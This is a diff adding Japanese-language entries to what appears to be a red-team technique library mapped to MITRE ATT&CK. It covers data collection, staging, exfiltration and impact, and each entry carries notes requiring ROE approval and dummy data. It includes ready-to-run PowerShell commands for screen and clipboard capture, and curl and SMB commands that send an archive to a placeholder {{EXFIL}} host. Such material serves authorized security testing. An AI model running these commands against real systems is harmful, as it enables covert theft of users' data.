+text = "キーロギングはキーボード入力（認証情報や個人情報を含み得る）を取得するため、隔離環境のダミーアカウントと許可された時間帯に限定し、事前にROEで承認を得る。入力内容は必要最小限のみ記録し、保存先と削除手順を定める。検証後はフックや常駐プロセスを削除し、取得データを確実に消去する。"
+[[entries.samples]]
+type = "note"
+id = "15-05"
+label = "キーロギングの実装方式"
+text = "代表的な方式はSetWindowsHookExによるフック、GetAsyncKeyState等のポーリング、Raw Inputの監視、フィルタードライバーによる入力傍受。ユーザー権限やプロセス保護（UIPI）の影響で動作が変わるため、環境依存の実装は本データに含めない。"
+
+[[entries]]
+phase = 15
+technique = "T1074"
+technique_name = "Data Staged"
+[[entries.samples]]
+type = "note"
+id = "15-06"
+label = "収集データのステージング手順"
+text = "収集したファイルをC:\\Temp\\stagingに集約し、ファイル一覧・ハッシュ・サイズを記録して持ち出し準備をする。対象拡張子と除外ルールを決め、機密や不要ファイルを混入させない。検証後はステージング先を削除する。"
+
+[[entries]]
+phase = 15
+technique = "T1113"
+technique_name = "Screen Capture"
+[[entries.samples]]
+type = "cmd"
+id = "15-07"
+label = "【高リスク】画面キャプチャ（プライバシー注意）"
+text = "powershell.exe -nop -c \"Add-Type -AssemblyName System.Windows.Forms,System.Drawing; $b=[System.Windows.Forms.SystemInformation]::VirtualScreen; $bmp=New-Object System.Drawing.Bitmap $b.Width,$b.Height; $g=[System.Drawing.Graphics]::FromImage($bmp); $g.CopyFromScreen($b.Location,[System.Drawing.Point]::Empty,$b.Size); $bmp.Save('C:\\Temp\\screen.png')\""
+
+[[entries]]
+phase = 15
+technique = "T1114"
+technique_name = "Email Collection"
+[[entries.samples]]
+type = "cmd"
+id = "15-08"
+label = "Outlookデータファイルの所在確認"
+text = "powershell.exe -nop -c \"Get-ChildItem $env:USERPROFILE -Recurse -Include *.pst,*.ost -ErrorAction SilentlyContinue | Select-Object FullName,Length\""
+[[entries.samples]]
+type = "note"
+id = "15-09"
+label = "【高リスク】メール収集の対象と前提"
+text = "OutlookのPST/OST、Exchange/EWS、Microsoft Graph等のメール取得は個人情報と業務情報を含むため、対象メールボックスと検索条件をROEで限定する。取得前に保持期間と法的な取扱いを確認し、ダミーデータでの検証を基本とする。検証後は取得ファイルを削除する。"
+
+[[entries]]
+phase = 15
+technique = "T1115"
+technique_name = "Clipboard Data"
+[[entries.samples]]
+type = "cmd"
+id = "15-10"
+label = "【高リスク】クリップボード内容を保存"
+text = "powershell.exe -nop -c \"Get-Clipboard | Set-Content C:\\Temp\\clip.txt\""
+
+[[entries]]
+phase = 15
+technique = "T1560.001"
+technique_name = "Archive via Utility"
+[[entries.samples]]
+type = "cmd"
+id = "15-11"
+label = "Compress-ArchiveでZIP化"
+text = "powershell.exe -nop -c \"Compress-Archive -Path C:\\Temp\\data -DestinationPath C:\\Temp\\out.zip\""
+[[entries.samples]]
+type = "cmd"
+id = "15-12"
+label = "tar.exeでアーカイブ作成"
+text = "tar.exe -a -cf C:\\Temp\\out.zip C:\\Temp\\data"
+
+[[entries]]
+phase = 16
+technique = "T1041"
+technique_name = "Exfiltration Over C2 Channel"
+[[entries.samples]]
+type = "artifact"
+id = "16-01"
+label = "C2チャネル経由で持ち出し"
+text = "確立済みのC2チャネル（HTTP/HTTPS等）に成果物を添付・分割して送信し、ダミーデータで経路と検知を確認する。実データは送らず、送信先・サイズ・ログを記録する。"
+
+[[entries]]
+phase = 16
+technique = "T1048"
+technique_name = "Exfiltration Over Alternative Protocol"
+[[entries.samples]]
+type = "cmd"
+id = "16-02"
+label = "【高リスク】SMB共有へ外部転送"
+text = "copy /y C:\\Temp\\out.zip \\\\{{EXFIL}}\\share\\out.zip"
+[[entries.samples]]
+type = "cmd"
+id = "16-03"
+label = "【高リスク】HTTP POSTで外部送信"
+text = "curl.exe -F \"file=@C:\\Temp\\out.zip\" http://{{EXFIL}}:{{LPORT}}/upload"
+
+[[entries]]
+phase = 16
+technique = "T1537"
+technique_name = "Transfer Data to Cloud Account"
+[[entries.samples]]
+type = "cmd"
+id = "16-04"
+label = "【要確認】rcloneでクラウドへ転送確認"
+text = "rclone.exe copy C:\\Temp\\staging remote:exfil --dry-run"
+[[entries.samples]]
+type = "note"
+id = "16-05"
+label = "【高リスク】クラウドアカウントへのデータ転送"
+text = "OneDrive/SharePoint、Google Drive、Dropbox、S3等のクラウドアカウントへデータを転送する際は、組織のテナントと許可された保存先を確認する。認証トークンは実値を記載せず、ダミーデータで転送経路とDLP・監査ログを確認する。検証後はアップロードしたファイルと共有リンクを削除する。"
+
+[[entries]]
+phase = 16
+technique = "T1567"
+technique_name = "Exfiltration Over Web Service"
+[[entries.samples]]
+type = "cmd"
+id = "16-06"
+label = "【高リスク】HTTPS PUTで成果物送信"
+text = "curl.exe -sS -T C:\\Temp\\out.zip https://{{EXFIL}}/upload"
+[[entries.samples]]
+type = "note"
+id = "16-07"
+label = "【ROE必須】Webサービス経由の持ち出し"
+text = "Webhook、ペースト、クラウドストレージ、メッセージングAPI等のWebサービス経由の持ち出しは、送信先とデータ種別をROEで承認する。実データは送らずダミーファイルで検証し、URL・送信時刻・サイズ・応答コードを記録する。検証後は送信先の成果物を削除し、DLPの検知を確認する。"
+
+[[entries]]
+phase = 17
+technique = "T1489"
+technique_name = "Service Stop"
+[[entries.samples]]
+type = "note"
+id = "17-01"
+label = "【ROE必須】サービス停止影響の検証手順"
+text = "サービス停止は可用性へ影響するため、対象サービス・時間帯・影響範囲・復旧手順をROEで事前承認する。実施は隔離環境または許可された検証サービスのみに限定し、停止コマンド自体は本データに含めない。実施後はサービス状態と依存サービス、イベントログを確認して記録し、速やかに元の状態へ戻す。"
+
+[[entries]]
+phase = 17
+technique = "T1529"
+technique_name = "System Shutdown/Reboot"
+[[entries.samples]]
+type = "note"
+id = "17-02"
+label = "【ROE必須】再起動影響の検証手順"
+text = "シャットダウンや再起動は可用性へ影響するため、対象ホスト・実施時間・業務影響・起動確認手順をROEで事前承認する。検証環境の対象ホスト以外では実施せず、shutdownコマンド等の実行例は本データに含めない。実施時は稼働中プロセスとサービス、イベントログを記録し、再起動後の状態を確認する。"
+
+[[entries]]
+phase = 17
+technique = "T1531"
+technique_name = "Account Access Removal"
+[[entries.samples]]
+type = "note"
+id = "17-03"
+label = "【ROE必須】アカウントアクセス削除の影響検証"
+text = "アカウントの無効化・パスワード変更・アクセス権削除は認証と業務へ影響するため、対象アカウントと復旧手順をROEで事前承認する。検証用の隔離アカウントに限定し、無効化や削除のコマンドは本データに含めない。実施後は認証ログと影響範囲を確認し、承認された手順で速やかに復元する。"
